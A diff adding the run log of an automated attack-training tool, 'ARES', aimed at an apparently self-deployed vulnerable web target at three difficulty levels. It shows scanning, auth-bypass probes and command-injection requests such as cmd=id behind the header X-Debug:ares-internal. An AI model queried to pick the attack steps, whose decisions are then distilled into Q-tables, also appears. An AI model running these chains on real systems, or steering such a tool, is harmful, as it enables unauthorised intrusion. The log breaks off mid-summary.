@@ -1,0 +1,2216 @@
+==========================================
+  ARES OVERNIGHT TRAINING
+  Started: Thu Apr  2 20:34:51 PDT 2026
+  Target: 44.222.186.39
+==========================================
+
+══════════════════════════════════════════
+  DEPLOYING: easy
+  Time: 20:34:51
+══════════════════════════════════════════
+[*] Deploying EASY difficulty...
+[+] EASY deployed
+
+Target: http://44.222.186.39
+Verify: curl -s http://44.222.186.39/ | grep -o '<title>.*</title>'
+  Training: 3 Claude + 3 independent
+[91m
+======================================================================[0m
+[91m  ARES SPECIALIST TRAINING + DISTILLATION[0m
+[91m  Target: 44.222.186.39[0m
+[95m  Phase 1: 3 cycles WITH Claude AI (teaching)[0m
+[93m  Phase 2: Distill decisions into Q-tables[0m
+[92m  Phase 3: 3 cycles WITHOUT Claude (testing)[0m
+[95m  AI: ONLINE[0m
+[91m======================================================================[0m
+[95m
+  ▶ PHASE 1: CLAUDE AI TRAINING (3 cycles)[0m
+[90m  ────────────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Train Cycle 1/3 ─────────────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.2s |   [200] / (1776b)[0m
+    [92m[  3]   3.2s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.2s |   [200] /cgi-bin/health (215b)[0m
+    [92m[  5]   3.2s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  6]   3.2s |   [200] /.backup/ (927b)[0m
+    [92m[  7]   3.2s |   [200] /robots.txt (83b)[0m
+    [92m[  8]   3.2s |   [200] /flag.txt (20b)[0m
+    [92m[  9]   3.2s |   [200] /uploads/ (712b)[0m
+    [92m[ 10]   3.2s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 11]   3.2s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 12]   3.3s | FAST HIT! /cgi-bin/health?cmd=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (12 steps)[0m
+[92m  │ ✓ learned: cmdi:python_wrapper on /cgi-bin/health?cmd=[0m
+[92m  │ ✓ FLAG PLANTED[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Train Cycle 2/3 ─────────────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.2s |   [200] / (182b)[0m
+    [92m[  3]   3.2s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.2s |   [200] /cgi-bin/health (215b)[0m
+    [92m[  5]   3.2s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  6]   3.2s |   [200] /.backup/ (927b)[0m
+    [92m[  7]   3.2s |   [200] /robots.txt (83b)[0m
+    [92m[  8]   3.2s |   [200] /flag.txt (12b)[0m
+    [92m[  9]   3.2s |   [200] /uploads/ (712b)[0m
+    [92m[ 10]   3.2s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 11]   3.2s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 12]   3.3s | FAST HIT! /cgi-bin/health?cmd=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (12 steps)[0m
+[92m  │ ✓ learned: cmdi:python_wrapper on /cgi-bin/health?cmd=[0m
+[92m  │ ✓ FLAG PLANTED[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Train Cycle 3/3 ─────────────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]  20.9s |   [200] / (182b)[0m
+    [92m[  3]  20.9s |   [200] /admin/ (708b)[0m
+    [92m[  4]  20.9s |   [200] /cgi-bin/health (215b)[0m
+    [92m[  5]  20.9s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  6]  20.9s |   [200] /.backup/ (927b)[0m
+    [92m[  7]  20.9s |   [200] /robots.txt (83b)[0m
+    [92m[  8]  20.9s |   [200] /flag.txt (12b)[0m
+    [92m[  9]  20.9s |   [200] /uploads/ (712b)[0m
+    [93m[ 10]  20.9s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 11]  26.1s | FAST HIT! /cgi-bin/health?cmd=id[0m
+[92m  │ ✓ CAPTURED in 26.1s (11 steps)[0m
+[92m  │ ✓ learned: learned: cmdi:python_wrapper on /cgi-bin/health?cmd=[0m
+[92m  │ ✓ FLAG PLANTED[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[93m
+  ▶ PHASE 2: DISTILLING 10 DECISIONS INTO Q-TABLES[0m
+[93m    cmdi: 10 Q-table updates[0m
+[93m    auth: 2 Q-table updates[0m
+[93m    meta: 10 Q-table updates[0m
+[93m    Playbook: {'success_chains': 10, 'auth_patterns': 1, 'endpoint_map': 2, 'param_winners': 2}[0m
+[93m    Learned: target=/cgi-bin/health, specialist=cmdi, params=['cmd'][0m
+[92m
+  ▶ PHASE 3: TESTING WITHOUT CLAUDE (3 cycles)[0m
+[90m  ────────────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Test Cycle 1/3 (NO API) ──────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.2s |   [200] / (182b)[0m
+    [92m[  3]   3.2s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.2s |   [200] /cgi-bin/health (215b)[0m
+    [92m[  5]   3.2s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  6]   3.2s |   [200] /.backup/ (927b)[0m
+    [92m[  7]   3.2s |   [200] /robots.txt (83b)[0m
+    [92m[  8]   3.2s |   [200] /flag.txt (12b)[0m
+    [92m[  9]   3.2s |   [200] /uploads/ (712b)[0m
+    [92m[ 10]   3.2s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 11]   3.2s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 12]   3.3s | FAST HIT! /cgi-bin/health?cmd=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (12 steps)[0m
+[92m  │ ✓ learned: cmdi:python_wrapper on /cgi-bin/health?cmd=[0m
+[92m  │ ✓ FLAG PLANTED — http://44.222.186.39/[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Test Cycle 2/3 (NO API) ──────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.1s |   [200] / (182b)[0m
+    [92m[  3]   3.1s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.1s |   [200] /cgi-bin/health (215b)[0m
+    [92m[  5]   3.1s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  6]   3.1s |   [200] /.backup/ (927b)[0m
+    [92m[  7]   3.1s |   [200] /robots.txt (83b)[0m
+    [92m[  8]   3.1s |   [200] /flag.txt (12b)[0m
+    [92m[  9]   3.1s |   [200] /uploads/ (712b)[0m
+    [92m[ 10]   3.1s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 11]   3.1s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 12]   3.3s | FAST HIT! /cgi-bin/health?cmd=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (12 steps)[0m
+[92m  │ ✓ learned: cmdi:python_wrapper on /cgi-bin/health?cmd=[0m
+[92m  │ ✓ FLAG PLANTED — http://44.222.186.39/[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Test Cycle 3/3 (NO API) ──────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.2s |   [200] / (182b)[0m
+    [92m[  3]   3.2s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.2s |   [200] /cgi-bin/health (215b)[0m
+    [92m[  5]   3.2s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  6]   3.2s |   [200] /.backup/ (927b)[0m
+    [92m[  7]   3.2s |   [200] /robots.txt (83b)[0m
+    [92m[  8]   3.2s |   [200] /flag.txt (12b)[0m
+    [92m[  9]   3.2s |   [200] /uploads/ (712b)[0m
+    [92m[ 10]   3.2s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 11]   3.2s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 12]   3.3s | FAST HIT! /cgi-bin/health?cmd=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (12 steps)[0m
+[92m  │ ✓ learned: cmdi:python_wrapper on /cgi-bin/health?cmd=[0m
+[92m  │ ✓ FLAG PLANTED — http://44.222.186.39/[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[91m
+======================================================================[0m
+[97m  TRAINING + DISTILLATION RESULTS[0m
+[91m======================================================================[0m
+[95m  WITH Claude AI:    3/3 captures (100%) | avg 10.9s[0m
+[92m  WITHOUT Claude AI: 3/3 captures (100%) | avg 3.3s[0m
+[97m  Speed change: +70% (negative = faster without AI)[0m
+[90m
+  Q-table sizes:[0m
+[90m    meta  : 7 entries[0m
+[90m    cmdi  : 136 entries, success=0%[0m
+[90m    auth  : 1 entries, success=0%[0m
+[90m
+  Distillation stats:[0m
+[90m    total_decisions: 10[0m
+[90m    successes: 10[0m
+[90m    success_rate: 1.0[0m
+[90m    avg_time: 38.934445428848264[0m
+[90m    playbook_entries: {'success_chains': 10, 'auth_patterns': 1, 'endpoint_map': 2, 'param_winners': 2}[0m
+[91m======================================================================[0m
+  Level easy complete at 20:36:14
+
+══════════════════════════════════════════
+  DEPLOYING: medium
+  Time: 20:36:14
+══════════════════════════════════════════
+[*] Deploying MEDIUM difficulty...
+[+] MEDIUM deployed
+
+Target: http://44.222.186.39
+Verify: curl -s http://44.222.186.39/ | grep -o '<title>.*</title>'
+  Training: 3 Claude + 3 independent
+[91m
+======================================================================[0m
+[91m  ARES SPECIALIST TRAINING + DISTILLATION[0m
+[91m  Target: 44.222.186.39[0m
+[95m  Phase 1: 3 cycles WITH Claude AI (teaching)[0m
+[93m  Phase 2: Distill decisions into Q-tables[0m
+[92m  Phase 3: 3 cycles WITHOUT Claude (testing)[0m
+[95m  AI: ONLINE[0m
+[91m======================================================================[0m
+[95m
+  ▶ PHASE 1: CLAUDE AI TRAINING (3 cycles)[0m
+[90m  ────────────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Train Cycle 1/3 ─────────────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.2s |   [200] / (1791b)[0m
+    [92m[  3]   3.2s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.2s |   [200] /cgi-bin/status (235b)[0m
+    [92m[  5]   3.2s |   [200] /cgi-bin/admin_panel (146b)[0m
+    [92m[  6]   3.2s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  7]   3.2s |   [200] /.backup/ (927b)[0m
+    [92m[  8]   3.2s |   [200] /robots.txt (83b)[0m
+    [92m[  9]   3.2s |   [200] /flag.txt (20b)[0m
+    [92m[ 10]   3.2s |   [200] /uploads/ (712b)[0m
+    [92m[ 11]   3.2s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 12]   3.2s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 13]   3.3s | FAST HIT! /cgi-bin/admin_panel?auth=granted&cmd=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (13 steps)[0m
+[92m  │ ✓ learned: auth:auth=granted -> cmdi:python_wrapper (cmd)[0m
+[92m  │ ✓ FLAG PLANTED[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Train Cycle 2/3 ─────────────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.2s |   [200] / (182b)[0m
+    [92m[  3]   3.2s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.2s |   [200] /cgi-bin/status (235b)[0m
+    [92m[  5]   3.2s |   [200] /cgi-bin/admin_panel (146b)[0m
+    [92m[  6]   3.2s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  7]   3.2s |   [200] /.backup/ (927b)[0m
+    [92m[  8]   3.2s |   [200] /robots.txt (83b)[0m
+    [92m[  9]   3.2s |   [200] /flag.txt (12b)[0m
+    [92m[ 10]   3.2s |   [200] /uploads/ (712b)[0m
+    [92m[ 11]   3.2s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 12]   3.2s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 13]   3.3s | FAST HIT! /cgi-bin/admin_panel?auth=granted&cmd=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (13 steps)[0m
+[92m  │ ✓ learned: auth:auth=granted -> cmdi:python_wrapper (cmd)[0m
+[92m  │ ✓ FLAG PLANTED[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Train Cycle 3/3 ─────────────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.1s |   [200] / (182b)[0m
+    [92m[  3]   3.1s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.1s |   [200] /cgi-bin/status (237b)[0m
+    [92m[  5]   3.1s |   [200] /cgi-bin/admin_panel (146b)[0m
+    [92m[  6]   3.1s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  7]   3.1s |   [200] /.backup/ (927b)[0m
+    [92m[  8]   3.1s |   [200] /robots.txt (83b)[0m
+    [92m[  9]   3.1s |   [200] /flag.txt (12b)[0m
+    [92m[ 10]   3.1s |   [200] /uploads/ (712b)[0m
+    [92m[ 11]   3.1s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 12]   3.1s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 13]   3.3s | FAST HIT! /cgi-bin/admin_panel?auth=granted&cmd=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (13 steps)[0m
+[92m  │ ✓ learned: auth:auth=granted -> cmdi:python_wrapper (cmd)[0m
+[92m  │ ✓ FLAG PLANTED[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[93m
+  ▶ PHASE 2: DISTILLING 13 DECISIONS INTO Q-TABLES[0m
+[93m    cmdi: 13 Q-table updates[0m
+[93m    auth: 5 Q-table updates[0m
+[93m    meta: 13 Q-table updates[0m
+[93m    Playbook: {'success_chains': 13, 'auth_patterns': 1, 'endpoint_map': 2, 'param_winners': 2}[0m
+[93m    Learned: target=/cgi-bin/health, specialist=cmdi, params=['cmd'][0m
+[92m
+  ▶ PHASE 3: TESTING WITHOUT CLAUDE (3 cycles)[0m
+[90m  ────────────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Test Cycle 1/3 (NO API) ──────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.2s |   [200] / (182b)[0m
+    [92m[  3]   3.2s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.2s |   [200] /cgi-bin/status (237b)[0m
+    [92m[  5]   3.2s |   [200] /cgi-bin/admin_panel (146b)[0m
+    [92m[  6]   3.2s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  7]   3.2s |   [200] /.backup/ (927b)[0m
+    [92m[  8]   3.2s |   [200] /robots.txt (83b)[0m
+    [92m[  9]   3.2s |   [200] /flag.txt (12b)[0m
+    [92m[ 10]   3.2s |   [200] /uploads/ (712b)[0m
+    [92m[ 11]   3.2s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 12]   3.2s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 13]   3.3s | FAST HIT! /cgi-bin/admin_panel?auth=granted&cmd=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (13 steps)[0m
+[92m  │ ✓ learned: auth:auth=granted -> cmdi:python_wrapper (cmd)[0m
+[92m  │ ✓ FLAG PLANTED — http://44.222.186.39/[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Test Cycle 2/3 (NO API) ──────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.2s |   [200] / (182b)[0m
+    [92m[  3]   3.2s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.2s |   [200] /cgi-bin/status (237b)[0m
+    [92m[  5]   3.2s |   [200] /cgi-bin/admin_panel (146b)[0m
+    [92m[  6]   3.2s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  7]   3.2s |   [200] /.backup/ (927b)[0m
+    [92m[  8]   3.2s |   [200] /robots.txt (83b)[0m
+    [92m[  9]   3.2s |   [200] /flag.txt (12b)[0m
+    [92m[ 10]   3.2s |   [200] /uploads/ (712b)[0m
+    [92m[ 11]   3.2s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 12]   3.2s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 13]   3.3s | FAST HIT! /cgi-bin/admin_panel?auth=granted&cmd=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (13 steps)[0m
+[92m  │ ✓ learned: auth:auth=granted -> cmdi:python_wrapper (cmd)[0m
+[92m  │ ✓ FLAG PLANTED — http://44.222.186.39/[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Test Cycle 3/3 (NO API) ──────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.2s |   [200] / (182b)[0m
+    [92m[  3]   3.2s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.2s |   [200] /cgi-bin/status (237b)[0m
+    [92m[  5]   3.2s |   [200] /cgi-bin/admin_panel (146b)[0m
+    [92m[  6]   3.2s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  7]   3.2s |   [200] /.backup/ (927b)[0m
+    [92m[  8]   3.2s |   [200] /robots.txt (83b)[0m
+    [92m[  9]   3.2s |   [200] /flag.txt (12b)[0m
+    [92m[ 10]   3.2s |   [200] /uploads/ (712b)[0m
+    [92m[ 11]   3.2s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 12]   3.2s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 13]   3.3s | FAST HIT! /cgi-bin/admin_panel?auth=granted&cmd=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (13 steps)[0m
+[92m  │ ✓ learned: auth:auth=granted -> cmdi:python_wrapper (cmd)[0m
+[92m  │ ✓ FLAG PLANTED — http://44.222.186.39/[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[91m
+======================================================================[0m
+[97m  TRAINING + DISTILLATION RESULTS[0m
+[91m======================================================================[0m
+[95m  WITH Claude AI:    3/3 captures (100%) | avg 3.3s[0m
+[92m  WITHOUT Claude AI: 3/3 captures (100%) | avg 3.3s[0m
+[97m  Speed change: -0% (negative = faster without AI)[0m
+[90m
+  Q-table sizes:[0m
+[90m    meta  : 7 entries[0m
+[90m    cmdi  : 136 entries, success=0%[0m
+[90m    auth  : 1 entries, success=0%[0m
+[90m
+  Distillation stats:[0m
+[90m    total_decisions: 13[0m
+[90m    successes: 13[0m
+[90m    success_rate: 1.0[0m
+[90m    avg_time: 30.715467122884895[0m
+[90m    playbook_entries: {'success_chains': 13, 'auth_patterns': 1, 'endpoint_map': 2, 'param_winners': 2}[0m
+[91m======================================================================[0m
+  Level medium complete at 20:37:16
+
+══════════════════════════════════════════
+  DEPLOYING: hard
+  Time: 20:37:16
+══════════════════════════════════════════
+[*] Deploying HARD difficulty...
+[+] HARD deployed
+
+Target: http://44.222.186.39
+Verify: curl -s http://44.222.186.39/ | grep -o '<title>.*</title>'
+  Training: 3 Claude + 3 independent
+[91m
+======================================================================[0m
+[91m  ARES SPECIALIST TRAINING + DISTILLATION[0m
+[91m  Target: 44.222.186.39[0m
+[95m  Phase 1: 3 cycles WITH Claude AI (teaching)[0m
+[93m  Phase 2: Distill decisions into Q-tables[0m
+[92m  Phase 3: 3 cycles WITHOUT Claude (testing)[0m
+[95m  AI: ONLINE[0m
+[91m======================================================================[0m
+[95m
+  ▶ PHASE 1: CLAUDE AI TRAINING (3 cycles)[0m
+[90m  ────────────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Train Cycle 1/3 ─────────────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.1s |   [200] / (1825b)[0m
+    [92m[  3]   3.1s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.1s |   [200] /cgi-bin/nettools (151b)[0m
+    [92m[  5]   3.1s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  6]   3.1s |   [200] /.backup/ (927b)[0m
+    [92m[  7]   3.1s |   [200] /robots.txt (83b)[0m
+    [92m[  8]   3.1s |   [200] /flag.txt (20b)[0m
+    [92m[  9]   3.1s |   [200] /uploads/ (712b)[0m
+    [92m[ 10]   3.1s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 11]   3.1s | FAST PATH: Checking learned chains against this target...[0m
+    [93m[ 12]   3.1s |   No learned chains match this target — full scan[0m
+    [95m[ 13]   3.1s | Claude analyzing recon...[0m
+    [95m[ 14]   9.5s |   AI: /cgi-bin/nettools explicitly mentions ping/dns actions suggesting comm[0m
+    [96m[ 15]   9.5s | Param fuzzing...[0m
+    [93m[ 16]  14.6s |   /.backup/: ['file', 'path', 'dir', 'filename', 'cmd', 'c', 'exec', 'command'][0m
+    [93m[ 17]  16.9s |   /admin/: ['username', 'password', 'user', 'pass', 'login', 'cmd', 'c', 'exec'][0m
+    [93m[ 18]  19.0s |   /uploads/: ['file', 'path', 'filename', 'upload', 'cmd', 'c', 'exec', 'command'][0m
+    [96m[ 19]  22.8s | Auth bypass probing...[0m
+    [92m[ 20]  55.3s |   BYPASS: /.backup/?token=true[0m
+    [92m[ 21]  55.3s |   BYPASS: /admin/?token=true[0m
+    [92m[ 22]  55.3s |   BYPASS: /uploads/?token=true[0m
+    [96m[ 23]  55.3s | Command injection...[0m
+    [96m[ 24] 106.9s |   Injecting behind /.backup/?token=true...[0m
+    [96m[ 25] 148.0s |   Injecting behind /admin/?token=true...[0m
+    [96m[ 26] 192.4s |   Injecting behind /uploads/?token=true...[0m
+    [96m[ 27] 234.3s | Probing hidden endpoints with custom headers...[0m
+    [95m[ 28] 234.5s |   Asking Claude about /cgi-bin/.debug (13b response)...[0m
+    [95m[ 29] 239.7s |   Claude suggests: ['X-Debug', 'X-Debug', 'X-Debug'][0m
+    [95m[ 30] 239.8s |   Asking Claude about /robots.txt (83b response)...[0m
+    [95m[ 31] 244.9s |   Claude suggests: ['X-Debug', 'X-Debug', 'X-Debug'][0m
+    [91m[ 32] 251.8s | RCE! Hidden endpoint /cgi-bin/.debug + header X-Debug:ares-internal + c=id[0m
+[92m  │ ✓ CAPTURED in 251.8s (32 steps)[0m
+[92m  │ ✓ auth:header(X-Debug:ares-internal) -> cmdi:direct(c) on /cgi-bin/.debug[0m
+[92m  │ ✓ FLAG PLANTED[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Train Cycle 2/3 ─────────────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.1s |   [200] / (182b)[0m
+    [92m[  3]   3.1s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.1s |   [200] /cgi-bin/nettools (151b)[0m
+    [92m[  5]   3.1s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  6]   3.1s |   [200] /.backup/ (927b)[0m
+    [92m[  7]   3.1s |   [200] /robots.txt (83b)[0m
+    [92m[  8]   3.1s |   [200] /flag.txt (12b)[0m
+    [92m[  9]   3.1s |   [200] /uploads/ (712b)[0m
+    [92m[ 10]   3.1s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 11]   3.1s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 12]   3.3s | FAST HIT! /cgi-bin/.debug + X-Debug:ares-internal + c=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (12 steps)[0m
+[92m  │ ✓ learned: auth:header(X-Debug:ares-internal) -> cmdi:direct(c) on /cgi-bin/.debug[0m
+[92m  │ ✓ FLAG PLANTED[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Train Cycle 3/3 ─────────────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.1s |   [200] / (182b)[0m
+    [92m[  3]   3.1s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.1s |   [200] /cgi-bin/nettools (151b)[0m
+    [92m[  5]   3.1s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  6]   3.1s |   [200] /.backup/ (927b)[0m
+    [92m[  7]   3.1s |   [200] /robots.txt (83b)[0m
+    [92m[  8]   3.1s |   [200] /flag.txt (12b)[0m
+    [92m[  9]   3.1s |   [200] /uploads/ (712b)[0m
+    [92m[ 10]   3.1s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 11]   3.1s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 12]   3.3s | FAST HIT! /cgi-bin/.debug + X-Debug:ares-internal + c=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (12 steps)[0m
+[92m  │ ✓ learned: auth:header(X-Debug:ares-internal) -> cmdi:direct(c) on /cgi-bin/.debug[0m
+[92m  │ ✓ FLAG PLANTED[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[93m
+  ▶ PHASE 2: DISTILLING 16 DECISIONS INTO Q-TABLES[0m
+[93m    cmdi: 16 Q-table updates[0m
+[93m    auth: 8 Q-table updates[0m
+[93m    meta: 16 Q-table updates[0m
+[93m    Playbook: {'success_chains': 16, 'auth_patterns': 2, 'endpoint_map': 3, 'param_winners': 3}[0m
+[93m    Learned: target=/cgi-bin/health, specialist=cmdi, params=['cmd'][0m
+[92m
+  ▶ PHASE 3: TESTING WITHOUT CLAUDE (3 cycles)[0m
+[90m  ────────────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Test Cycle 1/3 (NO API) ──────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.2s |   [200] / (182b)[0m
+    [92m[  3]   3.2s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.2s |   [200] /cgi-bin/nettools (151b)[0m
+    [92m[  5]   3.2s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  6]   3.2s |   [200] /.backup/ (927b)[0m
+    [92m[  7]   3.2s |   [200] /robots.txt (83b)[0m
+    [92m[  8]   3.2s |   [200] /flag.txt (12b)[0m
+    [92m[  9]   3.2s |   [200] /uploads/ (712b)[0m
+    [92m[ 10]   3.2s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 11]   3.2s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 12]   3.3s | FAST HIT! /cgi-bin/.debug + X-Debug:ares-internal + c=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (12 steps)[0m
+[92m  │ ✓ learned: auth:header(X-Debug:ares-internal) -> cmdi:direct(c) on /cgi-bin/.debug[0m
+[92m  │ ✓ FLAG PLANTED — http://44.222.186.39/[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Test Cycle 2/3 (NO API) ──────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.1s |   [200] / (182b)[0m
+    [92m[  3]   3.1s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.1s |   [200] /cgi-bin/nettools (151b)[0m
+    [92m[  5]   3.1s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  6]   3.1s |   [200] /.backup/ (927b)[0m
+    [92m[  7]   3.1s |   [200] /robots.txt (83b)[0m
+    [92m[  8]   3.1s |   [200] /flag.txt (12b)[0m
+    [92m[  9]   3.1s |   [200] /uploads/ (712b)[0m
+    [92m[ 10]   3.1s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 11]   3.1s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 12]   3.3s | FAST HIT! /cgi-bin/.debug + X-Debug:ares-internal + c=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (12 steps)[0m
+[92m  │ ✓ learned: auth:header(X-Debug:ares-internal) -> cmdi:direct(c) on /cgi-bin/.debug[0m
+[92m  │ ✓ FLAG PLANTED — http://44.222.186.39/[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[96m
+  ┌─ Test Cycle 3/3 (NO API) ──────────────────[0m
+    [96m[  1]   0.0s | Scanning endpoints...[0m
+    [92m[  2]   3.1s |   [200] / (182b)[0m
+    [92m[  3]   3.1s |   [200] /admin/ (708b)[0m
+    [92m[  4]   3.1s |   [200] /cgi-bin/nettools (151b)[0m
+    [92m[  5]   3.1s |   [200] /cgi-bin/.debug (13b)[0m
+    [92m[  6]   3.1s |   [200] /.backup/ (927b)[0m
+    [92m[  7]   3.1s |   [200] /robots.txt (83b)[0m
+    [92m[  8]   3.1s |   [200] /flag.txt (12b)[0m
+    [92m[  9]   3.1s |   [200] /uploads/ (712b)[0m
+    [92m[ 10]   3.1s |   [200] /.backup/config.php.bak (247b)[0m
+    [93m[ 11]   3.1s | FAST PATH: Checking learned chains against this target...[0m
+    [91m[ 12]   3.3s | FAST HIT! /cgi-bin/.debug + X-Debug:ares-internal + c=id[0m
+[92m  │ ✓ CAPTURED in 3.3s (12 steps)[0m
+[92m  │ ✓ learned: auth:header(X-Debug:ares-internal) -> cmdi:direct(c) on /cgi-bin/.debug[0m
+[92m  │ ✓ FLAG PLANTED — http://44.222.186.39/[0m
+[96m  └───────────────────────────────────────────────────────[0m
+[91m
+======================================================================[0m
+[97m  TRAINING + DISTILLATION RESULTS[0m
+[91m======================================================================[0m
+[95m  WITH Claude AI:    3/3 captures (100%) | avg 86.1s[0m
+[92m  WITHOUT Claude AI: 3/3 captures (100%) | avg 3.3s[0m
+[97m  Speed change: +96% (negative = faster without AI)[0m
+[90m
+  Q-table sizes:[0m
+[90m    meta  : 7 entries[0m
+[90m    cmdi  : 138 entries, success=0%[0m
+[90m    auth  : 2 entries, success=100%[0m
+[90m
+  Distillation stats:[0m
